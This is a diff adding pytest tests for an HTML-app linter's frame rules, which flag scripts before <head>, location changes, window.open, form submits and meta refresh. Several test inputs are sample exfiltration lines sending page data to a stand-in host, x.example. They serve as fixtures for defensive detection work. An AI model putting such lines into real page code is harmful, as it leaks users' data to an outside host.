@@ -313,6 +313,112 @@ def test_first_party_app_source_is_read_too(app):
     assert not any(r[0] in ("network", "param-undeclared") and r[2] == "app-src/vendor/tiny.js" for r in rules)  # not the app's code
 
 
+# ---------------------------------------------------------------- the frame: no data out
+@pytest.mark.parametrize("start", [
+    '<!doctype html>\n<html lang="en">\n<script>new WebSocket("wss://x.example")</script><head>',  # a script first
+    '<!doctype html>\n<p>hello</p><html lang="en">\n<head>',                                     # text first
+    '<!doctype html>\n<!-- <head> --><script>1</script><html lang="en">\n<head>',               # a head in a comment
+    '<!doctype html>\n<html lang="en">\n<head data-x="<script>">',                              # a tag in an attribute
+    '<!doctype html>\n<!-- never closed <html lang="en">\n<head>',
+])
+def test_a_page_that_does_not_begin_with_its_head_is_an_error(app, start):
+    _edit(app / "blocks/rig_app/index.html", '<!doctype html>\n<html lang="en">\n<head>', start)
+    [f] = _found(app, "frame-policy")
+    assert f["severity"] == "error" and f["file"] == "blocks/rig_app/index.html" and "<head>" in f["message"]
+
+
+def test_a_page_may_open_with_comments_and_without_html(app):
+    _edit(app / "blocks/rig_app/index.html", '<!doctype html>\n<html lang="en">\n<head>',
+          '﻿<!-- Rig app -->\n<!DOCTYPE html>\n<!-- built 2026-12-09 -->\n<head>')
+    assert _found(app, "frame-policy") == []
+
+
+@pytest.mark.parametrize("line, says", [
+    ('location.href = "https://x.example/?d=" + data;', "assigns location"),
+    ("window.location = next;", "assigns location"),
+    ("top.location.search = q;", "assigns location"),
+    ("document.location.assign(next);", "location.assign"),
+    ("location.replace(next);", "location.assign"),
+    ("window.open(next);", "window.open"),
+    ("document.forms[0].submit();", "submits a form"),
+    ("form.requestSubmit();", "submits a form"),
+])
+def test_navigating_opening_a_window_or_submitting_a_form_is_an_error(app, line, says):
+    _edit(app / "blocks/rig_app/app.js", "App.theme(", line + " App.theme(")
+    [f] = _found(app, "frame-navigation")
+    assert f["severity"] == "error" and says in f["message"] and f["line"] == 11
+    assert "openExternal" in f["message"] and "frame-src" in f["message"]
+
+
+@pytest.mark.parametrize("line", [
+    "var here = location.href;", 'location.hash = "#top";', "const location = {x: 1};", "let location = here;",
+    "rig.location = 2;", "new URL(location.href);", "db.open(name);", "location.reload();", "$(form).submit(onSubmit);",
+    'var s = "window.open(x)";',
+])
+def test_reading_location_or_a_name_that_only_looks_alike_is_not(app, line):
+    _edit(app / "blocks/rig_app/app.js", "App.theme(", line + " App.theme(")
+    assert _found(app, "frame-navigation") == []
+
+
+def test_a_refresh_is_an_error_and_a_new_window_link_a_warning(app):
+    _edit(app / "blocks/rig_app/index.html", '<meta charset="utf-8">',
+          '<meta charset="utf-8"><meta http-equiv="refresh" content="0;url=https://x.example/">')
+    _edit(app / "blocks/rig_app/index.html", '<div id="root"></div>', '<div id="root"><a href="#a" target="_blank">x</a></div>')
+    found = _found(app, "frame-navigation")
+    assert [(f["severity"], f["line"]) for f in found] == [("error", 3), ("warning", 6)]
+
+
+def test_inside_a_bundled_library_a_navigation_is_advice(app):
+    _write(app / "blocks/rig_app/lib.js", "/*! chartlib v2 | MIT */\n" + "var a=1;" * 500 + "function share(u){window.open(u)}\n")
+    _edit(app / "blocks/rig_app/block.json", '"assets": ["app.js"]', '"assets": ["app.js", "lib.js"]')
+    [f] = _found(app, "frame-navigation")
+    assert f["severity"] == "warning" and "bundled library" in f["message"]
+
+
+RENDERER = """<!doctype html>
+<html lang="en">
+<head><meta charset="utf-8"></head>
+<body><div id="chart"></div>
+<script>var rows = window.StrataBlock.data.rows;</script>
+</body>
+</html>
+"""
+
+
+def _block_module(root: Path, renderer: str = RENDERER) -> Path:
+    p = root / "charts"
+    _write(p / "module.json", json.dumps({"module_id": "charts", "module_type": "multi_page_app", "pages": []}))
+    _write(p / "blocks/timeseries/block.json", json.dumps({"contract": 1, "block": "timeseries", "version": "1.0.0",
+                                                            "entry": "renderer.html", "assets": []}))
+    _write(p / "blocks/timeseries/renderer.html", renderer)
+    return p
+
+
+def test_a_custom_blocks_frame_gets_the_same_rules(tmp_path):
+    clean = _block_module(tmp_path)
+    assert htmlapp.lint_blocks(clean) == [] and htmlapp.lint(clean) is None
+    bad = RENDERER.replace("<head>", "<script>1</script><head>").replace(
+        "var rows = window.StrataBlock.data.rows;", 'location.href = "https://x.example/?d=" + JSON.stringify(rows);')
+    _write(clean / "blocks/timeseries/renderer.html", bad)
+    rules = sorted((f["rule"], f["severity"]) for f in htmlapp.lint_blocks(clean))
+    assert rules == [("frame-navigation", "error"), ("frame-policy", "error")]
+    [nav] = [f for f in htmlapp.lint_blocks(clean) if f["rule"] == "frame-navigation"]
+    assert "a block's frame" in nav["message"] and "openExternal" not in nav["message"]
+
+
+def test_an_html_apps_own_package_is_not_linted_twice(app):
+    assert htmlapp.lint_blocks(app) is None
+
+
+def test_stratabi_lint_on_a_block_module_runs_the_frame_rules(tmp_path):
+    p = _block_module(tmp_path, RENDERER.replace("<head>", "<script>1</script><head>"))
+    r = _lint_cli(str(p))
+    assert r.returncode == 1 and "block lint  " in r.stdout and "error  frame-policy" in r.stdout
+    assert "block lint: 1 error(s), 0 warning(s)" in r.stdout
+    _write(p / "blocks/timeseries/renderer.html", RENDERER)
+    assert _lint_cli(str(p)).returncode == 0
+
+
 # ---------------------------------------------------------------- licences
 def test_a_vendored_library_without_any_notice_is_an_error(app):
     _write(app / "blocks/rig_app/vendor/chartlib.js", "window.chartlib = {};\n")
